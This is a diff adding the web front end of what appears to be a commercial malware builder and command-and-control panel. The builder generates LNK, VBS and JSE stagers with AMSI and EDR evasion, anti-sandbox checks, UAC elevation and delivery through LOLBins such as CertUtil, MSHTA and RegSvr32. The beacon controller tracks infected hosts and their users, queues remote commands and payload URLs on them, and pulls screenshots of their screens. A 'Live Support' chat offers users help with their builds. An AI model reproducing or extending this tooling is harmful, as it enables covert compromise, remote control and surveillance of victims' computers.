+    <div id="chat-win" class="hidden">
+      <div class="chat-head">
+        <div class="chat-head-icon"><i class="fas fa-headset"></i></div>
+        <div class="chat-head-text">
+          <h4>Live Support</h4>
+          <p>Typically replies in minutes</p>
+        </div>
+        <button class="chat-head-close" id="chat-close"><i class="fas fa-xmark"></i></button>
+      </div>
+      <div id="pinned-msg-container" class="hidden">
+        <i class="fas fa-thumbtack"></i>
+        <span id="pinned-msg-text"></span>
+      </div>
+      <div id="chat-msgs">
+        <div class="chat-msg support">👋 Hey! Need help with your stager build? Ask away.</div>
+      </div>
+      <div class="chat-input-row">
+        <input type="text" id="chat-input" placeholder="Type a message...">
+        <button class="chat-send-btn" id="chat-send"><i class="fas fa-paper-plane"></i></button>
+      </div>
+    </div>
+    <button id="chat-toggle" title="Live Support">
+      <i class="fas fa-comment-dots"></i>
+      <span id="chat-badge" class="hidden">0</span>
+    </button>
+  </div>
+
+  <!-- TOAST -->
+  <div id="toast">
+    <i class="fas fa-bell"></i>
+    <span id="toast-text"></span>
+  </div>
+
+  <!-- ═══════════════════════════════════════════════════════
+     JAVASCRIPT
+═══════════════════════════════════════════════════════ -->
+  <script>
+    // ─── THEME ───────────────────────────────────────────
+    const themeBtn = document.getElementById('theme-btn');
+    let theme = localStorage.getItem('bpTheme') || 'dark';
+    document.documentElement.setAttribute('data-theme', theme);
+    themeBtn.addEventListener('click', () => {
+      theme = theme === 'dark' ? 'light' : 'dark';
+      document.documentElement.setAttribute('data-theme', theme);
+      localStorage.setItem('bpTheme', theme);
+    });
+
+    // ─── CHECKBOX CUSTOM ────────────────────────────────
+    document.querySelectorAll('.chk').forEach(lbl => {
+      const inp = lbl.querySelector('input[type="checkbox"]');
+      inp.addEventListener('change', () => {
+        // handled by CSS via sibling selector
+      });
+    });
+
+    // ─── PAYLOAD SOURCE TOGGLE ──────────────────────────
+    const urlGrp = document.getElementById('url-group');
+    const fileGrp = document.getElementById('file-group');
+    const beaconOpts = document.getElementById('beacon-opts');
+    const beaconPillInp = document.getElementById('st3');
+
+    function onStagerTypeChange() {
+      const isBeacon = beaconPillInp.checked;
+      beaconOpts.classList.toggle('hidden', !isBeacon);
+      // Hide payload source section for beacon (it has its own callback)
+      urlGrp.closest('.section').style.display = isBeacon ? 'none' : '';
+      // Hide the old one-way callback field — Beacon C2 has its own URL field
+      document.getElementById('one-way-callback').style.display = isBeacon ? 'none' : '';
+    }
+    document.querySelectorAll('[name="stagerType"]').forEach(r => r.addEventListener('change', onStagerTypeChange));
+
+    document.querySelectorAll('[name="payloadSource"]').forEach(r => {
+      r.addEventListener('change', () => {
+        if (r.value === 'url') { urlGrp.classList.remove('hidden'); fileGrp.classList.add('hidden'); }
+        else { urlGrp.classList.add('hidden'); fileGrp.classList.remove('hidden'); }
+      });
+    });
+
+    // ─── ICON TOGGLE ────────────────────────────────────
+    document.getElementById('useIcon').addEventListener('change', function () {
+      document.getElementById('icon-selector').classList.toggle('hidden', !this.checked);
+    });
+
+    // ─── VHD WARN ───────────────────────────────────────
+    document.getElementById('vhdOutput').addEventListener('change', function () {
+      document.getElementById('vhd-warn').classList.toggle('hidden', !this.checked);
+      document.getElementById('m-vhd').className = 'metric-val ' + (this.checked ? 'mv-warn' : 'mv-idle');
+      document.getElementById('m-vhd').textContent = this.checked ? 'Enabled' : 'Disabled';
+      document.getElementById('m-vhd').prepend(Object.assign(document.createElement('span'), { style: 'display:block;width:6px;height:6px;border-radius:50%;background:currentColor;flex-shrink:0;margin-right:7px' }));
+    });
+
+    // ─── ANTI-SANDBOX METRIC ────────────────────────────
+    document.getElementById('antiSandbox').addEventListener('change', function () {
+      document.getElementById('m-sandbox').className = 'metric-val ' + (this.checked ? 'mv-ok' : 'mv-idle');
+      document.getElementById('m-sandbox').innerHTML = (this.checked ? 'Active' : 'Disabled');
+    });
+
+    // ─── LIVE METRICS ───────────────────────────────────
+    const encoderNames = ['CSS-Concat', 'XOR-Dual', 'AES-256', 'B64×3+Junk', 'Hex-Chunk', 'Base32'];
+    document.getElementById('encoderIndex').addEventListener('change', function () {
+      document.getElementById('m-encoder').textContent = encoderNames[this.value] || '';
+    });
+    document.getElementById('amsiMethod').addEventListener('change', function () {
+      document.getElementById('m-amsi').textContent = 'Method ' + this.value;
+    });
+    const deliveryShort = { 1: 'IWR', 2: 'CertUtil', 3: 'BitsAdmin', 4: 'WebClient', 5: 'RegSvr32', 6: 'Schtasks', 7: 'IWR Silent', 8: 'Reflect', 9: 'IEX', 10: 'Hollow', 11: 'MSHTA', 12: 'WMI', 13: 'Rundll32' };
+    document.getElementById('deliveryMethod').addEventListener('change', function () {
+      document.getElementById('m-delivery').textContent = deliveryShort[this.value] || this.value;
+    });
+    document.getElementById('uacElevation').addEventListener('change', function () {
+      const on = this.value === 'runas';
+      document.getElementById('m-uac').className = 'metric-val ' + (on ? 'mv-warn' : 'mv-idle');
+      document.getElementById('m-uac').textContent = on ? 'RunAs' : 'Silent';
+    });
+
+    // ─── LOG ────────────────────────────────────────────
+    const logCon = document.getElementById('logContainer');
+    function log(msg, type = 'dim') {
+      const line = document.createElement('span');
+      line.className = 'log-line ' + type;
+      const ts = new Date().toLocaleTimeString('en-GB', { hour: '2-digit', minute: '2-digit', second: '2-digit' });
+      line.textContent = '[' + ts + '] ' + msg;
+      logCon.appendChild(document.createElement('br'));
+      logCon.appendChild(line);
+      logCon.scrollTop = logCon.scrollHeight;
+    }
+    document.getElementById('clearLog').addEventListener('click', () => {
+      logCon.innerHTML = '<span class="log-line dim">// Log cleared.</span>';
+    });
+
+    // ─── BUILD REQUEST ───────────────────────────────────
+    function buildRequest() {
+      const isBeacon = beaconPillInp.checked;
+      if (isBeacon) {
+        return {
+          beaconBuild: true,
+          beaconUrl: document.getElementById('beaconUrl').value.trim(),
+          beaconExt: parseInt(document.getElementById('beaconExt').value),
+          beaconInterval: parseInt(document.getElementById('beaconInterval').value) || 30,
+          beaconPersist: parseInt(document.getElementById('beaconPersist').value),
+          outputBase: document.getElementById('outputBase').value.trim() || 'DESKTOP',
+          baseName: document.getElementById('baseName').value.trim() || 'Update',
+          // Full evasion stack — same settings as main stager
+          polyLevel: parseInt(document.getElementById('polyLevel').value) || 0,
+          amsiPolymorphism: document.getElementById('amsiPoly').value,
+          amsiMethod: parseInt(document.getElementById('amsiMethod').value),
+          edrEvasion: document.getElementById('edrEvasion').value,
+          encoderIndex: parseInt(document.getElementById('encoderIndex').value),
+        };
+      }
+      const payloadSource = document.querySelector('[name="payloadSource"]:checked').value;
+      const stagerType = parseInt(document.querySelector('[name="stagerType"]:checked').value);
+      const iconChoice = document.getElementById('iconChoice');
+      return {
+        stagerType,
+        outputBase: document.getElementById('outputBase').value.trim() || 'DESKTOP',
+        payloadSource,
+        payloadData: payloadSource === 'url'
+          ? { type: 'exe', url: document.getElementById('payloadUrl').value.trim() }
+          : { type: 'exe', b64: window._embeddedB64 || '', filename: window._embeddedFilename || 'payload.exe' },
+        polyLevel: parseInt(document.getElementById('polyLevel').value) || 0,
+        amsiPolymorphism: document.getElementById('amsiPoly').value,
+        amsiMethod: parseInt(document.getElementById('amsiMethod').value),
+        encoderIndex: parseInt(document.getElementById('encoderIndex').value),
+        edrEvasion: document.getElementById('edrEvasion').value,
+        deliveryMethod: document.getElementById('deliveryMethod').value,
+        execPath: document.getElementById('execPath').value.trim() || '%TEMP%',
+        delay: parseInt(document.getElementById('delay').value) || 10,
+        baseName: document.getElementById('baseName').value.trim() || 'Report',
+        uacElevation: document.getElementById('uacElevation').value,
+        minimize: document.getElementById('minimize').checked,
+        useIcon: document.getElementById('useIcon').checked,
+        iconChoice: iconChoice ? iconChoice.value : 'pic',
+        vhdOutput: document.getElementById('vhdOutput').checked,
+        antiSandbox: document.getElementById('antiSandbox').checked,
+        beaconUrl: document.getElementById('beaconCallbackUrl').value.trim(),
+      };
+    }
+
+    // ─── FILE READER ─────────────────────────────────────
+    document.getElementById('payloadFile').addEventListener('change', function () {
+      const f = this.files[0];
+      if (!f) return;
+      window._embeddedFilename = f.name;
+      const reader = new FileReader();
+      reader.onload = (e) => { window._embeddedB64 = (e.target.result || '').split(',')[1] || ''; };
+      reader.readAsDataURL(f);
+      log('File loaded: ' + f.name + ' (' + (f.size / 1024).toFixed(1) + ' KB)', 'inf');
+    });
+
+    // ─── GENERATE ────────────────────────────────────────
+    const genBtn = document.getElementById('generateBtn');
+    const btnLabel = document.getElementById('btn-label');
+
+    genBtn.addEventListener('click', async () => {
+      const params = buildRequest();
+
+      // Basic validation
+      if (params.payloadSource === 'url' && !params.payloadData.url) {
+        log('❌ Payload URL is required.', 'err'); return;
+      }
+      if (params.payloadSource === 'embedded' && !params.payloadData.b64) {
+        log('❌ Select a file to embed first.', 'err'); return;
+      }
+
+      genBtn.classList.add('loading');
+      btnLabel.textContent = 'Building...';
+      log('🔧 Initializing build pipeline...', 'inf');
+      if (params.beaconBuild) {
+        log('   📡 Mode: Two-way Beacon C2 | Output: ' + (params.beaconExt === 2 ? '.JSE' : '.VBS') + ' | Interval: ' + params.beaconInterval + 'min', 'dim');
+      } else {
+        log('   Stager: ' + ['LNK', 'VBS', 'JSE'][params.stagerType] + ' | Encoder: ' + encoderNames[params.encoderIndex] + ' | Delivery: ' + (deliveryShort[params.deliveryMethod] || params.deliveryMethod), 'dim');
+        if (params.antiSandbox) log('   🛡 Anti-Sandbox checks injected.', 'dim');
+        if (params.vhdOutput) log('   💿 VHD packaging enabled.', 'dim');
+      }
+
+      try {
+        const res = await fetch('/api/generate', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(params)
+        });
+        const data = await res.json();
+        if (data.success) {
+          log('✅ Stager built successfully!', 'ok');
+          log('   Saved → ' + data.save_path, 'ok');
+          const fname = data.save_path.split(/[\\/]/).pop();
+          document.getElementById('dl-filename').textContent = fname;
+          document.getElementById('dl-filepath').textContent = data.save_path;
+          document.getElementById('dl-wrap').classList.remove('hidden');
+          const dlBtn = document.getElementById('downloadBtn');
+          dlBtn.disabled = false;
+          dlBtn.onclick = () => { window.location.href = '/api/download?path=' + encodeURIComponent(data.save_path); };
+        } else {
+          log('❌ Build failed: ' + data.error, 'err');
+        }
+      } catch (e) {
+        log('❌ Network error: ' + e.message, 'err');
+      }
+      genBtn.classList.remove('loading');
+      btnLabel.textContent = 'Generate Bypasser';
+    });
+
+    // ─── CHAT ────────────────────────────────────────────
+    const chatToggle = document.getElementById('chat-toggle');
+    const chatWin = document.getElementById('chat-win');
+    const chatClose = document.getElementById('chat-close');
+    const chatInput = document.getElementById('chat-input');
+    const chatSend = document.getElementById('chat-send');
+    const chatMsgs = document.getElementById('chat-msgs');
+    const chatBadge = document.getElementById('chat-badge');
+
+    let userId = localStorage.getItem('bp_uid');
+    if (!userId) { userId = 'U-' + Math.floor(Math.random() * 90000 + 10000); localStorage.setItem('bp_uid', userId); }
+
+    let chatHistory = JSON.parse(localStorage.getItem('bp_chat') || '[]');
+    let lastBroadcastId = parseInt(localStorage.getItem('bp_lastbc') || '0');
+    let unread = 0;
+
+    function saveChatHistory() { localStorage.setItem('bp_chat', JSON.stringify(chatHistory)); }
+    function renderMessages() {
+      chatMsgs.innerHTML = '';
+      chatHistory.forEach(m => {
+        const d = document.createElement('div');
+        d.className = 'chat-msg ' + (m.sender === 'user' ? 'user' : 'support');
+        d.textContent = m.text;
+        chatMsgs.appendChild(d);
+      });
+      chatMsgs.scrollTop = chatMsgs.scrollHeight;
+    }
+    renderMessages();
+
+    chatToggle.addEventListener('click', () => {
+      chatWin.classList.toggle('hidden');
+      if (!chatWin.classList.contains('hidden')) { unread = 0; chatBadge.classList.add('hidden'); renderMessages(); }
+    });
+    chatClose.addEventListener('click', () => chatWin.classList.add('hidden'));
+
+    async function sendMsg() {
+      const txt = chatInput.value.trim(); if (!txt) return;
+      chatHistory.push({ sender: 'user', text: txt });
+      saveChatHistory(); renderMessages(); chatInput.value = '';
+      try {
+        await fetch('/api/chat/send', {
+          method: 'POST', headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ msg: txt, userId })
+        });
+      } catch (e) { }
+    }
+    chatSend.addEventListener('click', sendMsg);
+    chatInput.addEventListener('keypress', e => { if (e.key === 'Enter') sendMsg(); });
+
+    // ─── SYNC ─────────────────────────────────────────────
+    let lastNote = '';
+    async function syncChat() {
+      try {
+        const res = await fetch('/api/chat/sync?userId=' + userId);
+        if (!res.ok) return;
+        const data = await res.json();
+        let hasNew = false;
+
+        const pinCon = document.getElementById('pinned-msg-container');
+        const pinTxt = document.getElementById('pinned-msg-text');
+        if (data.pinned && data.pinned !== '') {
+          if (pinTxt.textContent !== data.pinned) { pinTxt.textContent = data.pinned; hasNew = true; }
+          pinCon.classList.remove('hidden');
+        } else { pinCon.classList.add('hidden'); }
+
+        (data.replies || []).forEach(r => {
+          const rText = typeof r === 'string' ? r : r.text;
+          const rId = typeof r === 'string' ? null : r.id;
+          if (rId != null) {
+            if (!chatHistory.find(m => m.msgId === rId)) { chatHistory.push({ sender: 'support', text: rText, msgId: rId }); hasNew = true; }
+          } else {
+            if (!chatHistory.find(m => m.text === rText && m.sender === 'support' && m.msgId == null)) { chatHistory.push({ sender: 'support', text: rText }); hasNew = true; }
+          }
+        });
+        (data.broadcasts || []).forEach(b => {
+          if (b.id > lastBroadcastId) {
+            chatHistory.push({ sender: 'support', text: b.text }); lastBroadcastId = b.id;
+            localStorage.setItem('bp_lastbc', lastBroadcastId); hasNew = true;
+          }
+        });
+
+        if (hasNew) {
+          saveChatHistory(); renderMessages();
+          if (chatWin.classList.contains('hidden')) { unread++; chatBadge.textContent = unread; chatBadge.classList.remove('hidden'); }
+        }
+
+        if (data.notification && data.notification !== '' && data.notification !== lastNote) {
+          lastNote = data.notification;
+          const toast = document.getElementById('toast');
+          document.getElementById('toast-text').textContent = data.notification;
+          toast.classList.add('show');
+          if (chatWin.classList.contains('hidden')) { unread++; chatBadge.textContent = unread; chatBadge.classList.remove('hidden'); }
+          setTimeout(() => toast.classList.remove('show'), 6000);
+        }
+      } catch (e) { }
+    }
+    syncChat();
+    setInterval(syncChat, 3000);
+
+    // ─── BEACON LOG POLLING ──────────────────────────────
+    const beaconCon = document.getElementById('beaconContainer');
+    const beaconBadge = document.getElementById('beacon-count-badge');
+    const beaconPill = document.getElementById('beacon-live-pill');
+    let lastBeaconCount = 0;
+    let displayedBeaconIds = new Set();
+
+    async function pollBeacons() {
+      try {
+        const res = await fetch('/api/beacons');
+        if (!res.ok) return;
+        const data = await res.json();
+        const hits = data.hits || [];
+        if (hits.length === 0) return;
+
+        // Show live indicator
+        beaconPill.style.display = 'inline-flex';
+        beaconBadge.style.display = 'inline-block';
+        beaconBadge.textContent = hits.length + ' hit' + (hits.length !== 1 ? 's' : '');
+
+        let hasNew = false;
+        hits.forEach(h => {
+          if (!displayedBeaconIds.has(h.id)) {
+            displayedBeaconIds.add(h.id);
+            hasNew = true;
+            const row = document.createElement('div');
+            row.style.cssText = 'padding:8px 0;border-bottom:1px solid rgba(255,255,255,0.05);line-height:1.7;';
+            row.innerHTML = (
+              '<span style="color:#f59e0b">▶ ' + h.ts + '</span>\n' +
+              '<span style="color:#60a5fa">   IP:   </span><span style="color:#e2e8f0">' + h.ip + '</span>\n' +
+              '<span style="color:#60a5fa">   UUID: </span><span style="color:#a5b4fc">' + h.uuid + '</span>\n' +
+              '<span style="color:#60a5fa">   Host: </span><span style="color:#34d399">' + h.hostname + ' / ' + h.username + '</span>'
+            ).replace(/\n/g, '<br>');
+            // Prepend so newest is first
+            if (beaconCon.firstChild && beaconCon.firstChild.style && !beaconCon.firstChild.style.padding) {
+              beaconCon.innerHTML = '';
+            }
+            beaconCon.insertBefore(row, beaconCon.firstChild);
+          }
+        });
+
+        if (hasNew && hits.length > lastBeaconCount) {
+          lastBeaconCount = hits.length;
+        }
+      } catch (e) { }
+    }
+
+    document.getElementById('clearBeacons').addEventListener('click', () => {
+      beaconCon.innerHTML = '<span style="color:#475569">// Log cleared.</span>';
+      displayedBeaconIds.clear();
+      lastBeaconCount = 0;
+      beaconBadge.style.display = 'none';
+    });
+
+    pollBeacons();
+    setInterval(pollBeacons, 3000);
+
+    // ─── VIEW SWITCH ─────────────────────────────────────
+    function switchView(v) {
+      const isBeacon = v === 'beacon';
+      document.getElementById('view-builder').style.display = isBeacon ? 'none' : '';
+      document.getElementById('view-beacon').classList.toggle('active', isBeacon);
+      document.getElementById('tab-builder').classList.toggle('active', !isBeacon);
+      document.getElementById('tab-beacon').classList.toggle('active', isBeacon);
+      if (isBeacon) { bcPollSessions(); history.replaceState(null, '', '/beacon'); }
+      else { history.replaceState(null, '', '/'); }
+    }
+
+    // Auto-switch if navigated to /beacon
+    if (location.pathname === '/beacon') switchView('beacon');
+
+    // ─── BEACON C2 CONTROLLER ────────────────────────────
+    let bcSessions = [];
+    let bcSelUuid = null;
+    let bcInitialPoll = true;
+    let bcTaskPollId = null;
+    // Online = last seen within 30 minutes (matches server-side threshold)
+    const BC_ONLINE = 30 * 60 * 1000;
+
+    const ipCache = {};
+    async function bcGetCountry(ip) {
+      if(ip === '127.0.0.1' || ip === '::1') return '🌐 Localhost';
+      if(ipCache[ip]) return ipCache[ip];
+      try {
+        const r = await fetch('http://ip-api.com/json/' + ip + '?fields=country,countryCode');
+        const d = await r.json();
+        const str = d.country ? `[${d.countryCode}] ${d.country}` : '🌐 Unknown';
+        ipCache[ip] = str;
+        return str;
+      } catch(e) {
+        return '🌐 Unknown';
+      }
+    }
+
+    function bcEsc(s) {
+      return String(s || '').replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;').replace(/"/g, '&quot;');
+    }
+    function bcSince(ts) {
+      if (!ts) return '—';
+      const s = Math.floor((Date.now() - new Date(ts.replace(' ', 'T')).getTime()) / 1000);
+      if (s < 60) return s + 's'; if (s < 3600) return Math.floor(s / 60) + 'm'; return Math.floor(s / 3600) + 'h';
+    }
+    function bcOnline(ts) {
+      if (!ts) return false;
+      return (Date.now() - new Date(ts.replace(' ', 'T')).getTime()) < BC_ONLINE;
+    }
+    // ── Persistent activity log via localStorage ──────────
+    function bcLog(msg, type = 'dim', restore = false) {
+      const box = document.getElementById('bc-log-box');
+      const ts = new Date().toLocaleTimeString('en-GB', { hour: '2-digit', minute: '2-digit', second: '2-digit' });
+      const ln = document.createElement('span');
+      ln.className = 'log-line ' + (type === 'ok' ? 'ok' : type === 'warn' ? 'warn' : type === 'err' ? 'err' : type === 'inf' ? 'inf' : 'dim');
+      ln.textContent = '[' + ts + '] ' + msg;
+      box.appendChild(document.createElement('br'));
+      box.appendChild(ln);
+      box.scrollTop = box.scrollHeight;
+      if (!restore) {
+        const logs = JSON.parse(localStorage.getItem('bc_logs') || '[]');
+        logs.push({ ts: new Date().toISOString(), msg, type });
+        if (logs.length > 200) logs.splice(0, logs.length - 200);
+        localStorage.setItem('bc_logs', JSON.stringify(logs));
+      }
+    }
+    function bcRestoreLogs() {
+      try {
+        const logs = JSON.parse(localStorage.getItem('bc_logs') || '[]');
+        if (logs.length) { document.getElementById('bc-log-box').innerHTML = ''; }
+        logs.forEach(l => bcLog(l.msg, l.type, true));
+      } catch (e) { }
+    }
+
+    async function bcPollSessions() {
+      try {
+        const res = await fetch('/api/beacon/sessions');
+        if (!res.ok) return;
+        const data = await res.json();
+        const prev = bcSessions.map(s => s.uuid);
+        bcSessions = data.sessions || [];
+
+        // detect new & fetch countries
+        if (!bcInitialPoll) {
+          bcSessions.forEach(async s => {
+            if (!s.country) s.country = await bcGetCountry(s.ip);
+            if (!prev.includes(s.uuid)) {
+              bcLog('🛰 New beacon: ' + s.hostname + ' / ' + s.username + ' (' + s.ip + ' - ' + s.country + ')', 'warn');
+              // toast
+              const t = document.getElementById('toast');
+              document.getElementById('toast-text').textContent = '🛰 Beacon: ' + s.hostname + ' — ' + s.country;
+              t.style.borderLeftColor = '#f59e0b'; t.classList.add('show');
+              setTimeout(() => { t.classList.remove('show'); t.style.borderLeftColor = ''; }, 5000);
+            }
+          });
+        } else {
+          // silently load flags for existing items on fresh load
+          bcSessions.forEach(async s => {
+            if (!s.country) s.country = await bcGetCountry(s.ip);
+          });
+        }
+        
+        bcInitialPoll = false;
+
+        const onlineN = bcSessions.filter(s => bcOnline(s.last_seen)).length;
+        document.getElementById('bc-total').textContent = bcSessions.length;
+        document.getElementById('bc-online').textContent = onlineN;
+        document.getElementById('bc-hits').textContent = bcSessions.reduce((a, s) => a + s.hits, 0);
+        document.getElementById('bc-session-tag').textContent = bcSessions.length + ' session' + (bcSessions.length !== 1 ? 's' : '');
+        // topbar badge
+        const pill = document.getElementById('beacon-online-pill');
+        if (onlineN > 0) { pill.style.display = ''; pill.textContent = onlineN + ' online'; }
+        else { pill.style.display = 'none'; }
+
+        bcRenderSessions();
+      } catch (e) { }
+    }
+
+    function bcRenderSessions() {
+      const tbody = document.getElementById('bc-tbody');
+      if (!bcSessions.length) {
+        tbody.innerHTML = '<tr><td colspan="7" class="bc-empty"><i class="fas fa-satellite-dish"></i>No beacons yet — deploy a Beacon C2 stager.</td></tr>';
+        return;
+      }
+      tbody.innerHTML = '';
+      bcSessions.forEach(s => {
+        const ctry = s.country || ipCache[s.ip] || '...';
+        const online = bcOnline(s.last_seen);
+        const tr = document.createElement('tr');
+        if (s.uuid === bcSelUuid) tr.classList.add('selected');
+        tr.innerHTML = `
+      <td><span class="${online ? 's-online' : 's-offline'}">${online ? 'Online' : 'Offline'}</span></td>
+      <td style="font-weight:600;color:var(--text)">${bcEsc(s.hostname)}</td>
+      <td style="color:var(--text-2)">${bcEsc(s.username)}</td>
+      <td style="font-family:'JetBrains Mono',monospace;font-size:11px;color:#60a5fa">${bcEsc(s.ip)}<br><span style="font-size:9.5px;color:#94a3b8;font-family:Inter">${bcEsc(ctry)}</span></td>
+      <td><span class="uuid-s" title="${bcEsc(s.uuid)}">${bcEsc((s.uuid || '').substring(0, 18) + '...')}</span></td>
+      <td style="font-size:11px;color:var(--text-3)">${bcSince(s.last_seen)} ago</td>
+      <td><span class="hits-b">${s.hits}</span></td>
+      <td><button onclick="event.stopPropagation();showDeleteDbModal('${bcEsc(s.uuid)}','${bcEsc(s.hostname)}')" title="Remove session from DB" style="width:22px;height:22px;border-radius:5px;border:1px solid rgba(239,68,68,0.25);background:rgba(239,68,68,0.07);color:#f87171;cursor:pointer;display:grid;place-items:center;font-size:11px"><i class="fas fa-trash-can"></i></button></td>`;
+        tr.addEventListener('click', () => bcSelect(s));
+        tbody.appendChild(tr);
+      });
+    }
+
+    function bcSelect(s) {
+      bcSelUuid = s.uuid;
+      bcRenderSessions();
+      document.getElementById('bc-placeholder').classList.add('hidden');
+      document.getElementById('bc-task-form').classList.remove('hidden');
+      document.getElementById('bc-sel-host').textContent = s.hostname + ' / ' + s.username + ' (' + s.ip + ')';
+      document.getElementById('bc-sel-uuid').textContent = s.uuid;
+      bcLog('🎯 Selected: ' + s.hostname + ' — ' + s.uuid, 'inf');
+      bcLoadTasks(s.uuid);
+      bcLoadScreenshots(s.uuid);
+      // Refresh task queue every 4s, screenshots every 8s
+      clearInterval(bcTaskPollId);
+      bcTaskPollId = setInterval(() => {
+        if (bcSelUuid) bcLoadTasks(bcSelUuid);
+        if (bcSelUuid) bcLoadScreenshots(bcSelUuid);
+      }, 4000);
+    }
+
+    function bcTab(tab) {
+      document.getElementById('bc-pane-url').classList.toggle('hidden', tab !== 'url');
+      document.getElementById('bc-pane-upload').classList.toggle('hidden', tab !== 'upload');
+      document.getElementById('bttab-url').classList.toggle('active', tab === 'url');
+      document.getElementById('bttab-upload').classList.toggle('active', tab === 'upload');
+    }
+
+    document.getElementById('bc-send-url').addEventListener('click', async () => {
+      const url = document.getElementById('bc-url-inp').value.trim();
+      if (!bcSelUuid) { alert('Select a beacon first'); return; }
+      if (!url) { alert('Enter a payload URL'); return; }
+      try {
+        const r = await fetch('/api/beacon/task', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ uuid: bcSelUuid, task_type: 'URL', content: url }) });
+        const d = await r.json();
+        if (d.success) { bcLog('📦 URL task queued → ' + url.substring(0, 60), 'ok'); document.getElementById('bc-url-inp').value = ''; bcLoadTasks(bcSelUuid); }
+        else { bcLog('❌ Error: ' + d.error, 'err'); }
+      } catch (e) { bcLog('❌ Network error', 'err'); }
+    });
+
+    document.getElementById('bc-send-upload').addEventListener('click', async () => {
+      const fi = document.getElementById('bc-file-inp');
+      if (!bcSelUuid) { alert('Select a beacon first'); return; }
+      if (!fi.files[0]) { alert('Choose a file'); return; }
+      const file = fi.files[0];
+      const reader = new FileReader();
+      reader.onload = async e => {
+        const b64 = (e.target.result || '').split(',')[1] || '';
+        try {
+          const r = await fetch('/api/beacon/upload', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ uuid: bcSelUuid, filename: file.name, file_b64: b64 }) });
+          const d = await r.json();
+          if (d.success) { bcLog('📤 Uploaded ' + file.name + ' — URL task queued for next check-in', 'ok'); fi.value = ''; bcLoadTasks(bcSelUuid); }
+          else { bcLog('❌ Upload error: ' + d.error, 'err'); }
+        } catch (e) { bcLog('❌ Network error', 'err'); }
+      };
+      reader.readAsDataURL(file);
+    });
+
+    document.getElementById('bc-send-cmd').addEventListener('click', async () => {
+      const cmd = document.getElementById('bc-cmd-inp').value.trim();
+      if (!bcSelUuid) { alert('Select a beacon first'); return; }
+      if (!cmd) { alert('Enter a command'); return; }
+      const b64cmd = btoa(unescape(encodeURIComponent(cmd)));
+      try {
+        const r = await fetch('/api/beacon/task', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ uuid: bcSelUuid, task_type: 'CMD', content: b64cmd }) });
+        const d = await r.json();
+        if (d.success) { bcLog('⚡ CMD queued: ' + cmd.substring(0, 50), 'warn'); document.getElementById('bc-cmd-inp').value = ''; bcLoadTasks(bcSelUuid); }
+        else { bcLog('❌ Error: ' + d.error, 'err'); }
+      } catch (e) { bcLog('❌ Network error', 'err'); }
+    });
+
+    document.getElementById('bc-clear-log').addEventListener('click', () => {
+      document.getElementById('bc-log-box').innerHTML = '<span style="color:#475569">// Log cleared.</span>';
+      localStorage.removeItem('bc_logs');
+    });
+
+    // ── Screenshot ────────────────────────────────────────
+    document.getElementById('bc-screenshot-btn').addEventListener('click', async () => {
+      if (!bcSelUuid) return;
+      const s = bcSessions.find(x => x.uuid === bcSelUuid);
+      const host = s ? s.hostname : bcSelUuid;
+      const btn = document.getElementById('bc-screenshot-btn');
+      btn.disabled = true;
+      btn.innerHTML = '<i class="fas fa-circle-notch fa-spin"></i> Queuing...';
+      try {
+        const r = await fetch('/api/beacon/task', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ uuid: bcSelUuid, task_type: 'SCREENSHOT', content: '-' })
+        });
+        const d = await r.json();
+        if (d.success) {
+          bcLog('📸 Screenshot queued for ' + host + ' — will arrive on next check-in', 'inf');
+          bcLoadTasks(bcSelUuid);
+          // poll for the screenshot arriving
+          let polls = 0;
+          const poller = setInterval(async () => {
+            polls++;
+            await bcLoadScreenshots(bcSelUuid);
+            if (polls >= 20) clearInterval(poller);
+          }, 4000);
+        } else {
+          bcLog('❌ Screenshot error: ' + d.error, 'err');
+        }
+      } catch (e) { bcLog('❌ Network error', 'err'); }
+      setTimeout(() => {
+        btn.disabled = false;
+        btn.innerHTML = '<i class="fas fa-camera"></i> Screenshot';
+      }, 3000);
+    });
+
+    async function bcLoadScreenshots(uuid) {
+      if (!uuid) return;
+      try {
+        const r = await fetch('/api/beacon/screenshots?uuid=' + encodeURIComponent(uuid));
+        const d = await r.json();
+        const shots = d.screenshots || [];
+        const grid  = document.getElementById('bc-shots-grid');
+        const cnt   = document.getElementById('bc-shot-count');
+        cnt.textContent = shots.length;
+        if (!shots.length) {
+          grid.innerHTML = '<span style="color:var(--text-3);font-size:11px">No screenshots yet. Click Screenshot to request one.</span>';
+          return;
+        }
+        grid.innerHTML = '';
+        shots.forEach(sh => {
+          const wrap = document.createElement('div');
+          wrap.style.cssText = 'position:relative;cursor:pointer;border-radius:6px;overflow:hidden;border:1px solid rgba(96,165,250,0.2);background:#0a0a0f;';
+          wrap.title = sh.ts;
+          wrap.innerHTML = `
+            <img src="data:image/png;base64,${sh.img}" style="width:100%;display:block;object-fit:cover;aspect-ratio:16/9;" loading="lazy">
+            <div style="position:absolute;bottom:0;left:0;right:0;padding:3px 5px;background:rgba(0,0,0,0.7);font-size:9px;color:#94a3b8;text-overflow:ellipsis;overflow:hidden;white-space:nowrap">${sh.ts}</div>`;
+          wrap.addEventListener('click', () => bcShotLightbox(sh));
+          grid.appendChild(wrap);
+        });
+      } catch (e) {}
+    }
+
+    function bcShotLightbox(sh) {
+      const lb = document.createElement('div');
+      lb.style.cssText = 'position:fixed;inset:0;background:rgba(0,0,0,0.92);backdrop-filter:blur(6px);z-index:10000;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:20px;';
+      lb.innerHTML = `
+        <div style="width:100%;max-width:1200px;">
+          <div style="display:flex;align-items:center;justify-content:space-between;margin-bottom:10px;">
+            <span style="color:#60a5fa;font-size:12px;font-weight:700;"><i class="fas fa-camera" style="margin-right:6px"></i> ${bcEsc(sh.hostname)} — ${bcEsc(sh.ts)}</span>
+            <button id="lb-close" style="background:none;border:1px solid rgba(255,255,255,0.15);color:#fff;padding:4px 12px;border-radius:6px;cursor:pointer;font-size:13px;">✕ Close</button>
+          </div>
+          <img src="data:image/png;base64,${sh.img}" style="width:100%;border-radius:8px;border:1px solid rgba(96,165,250,0.2);box-shadow:0 8px 40px rgba(0,0,0,0.8);">
+        </div>`;
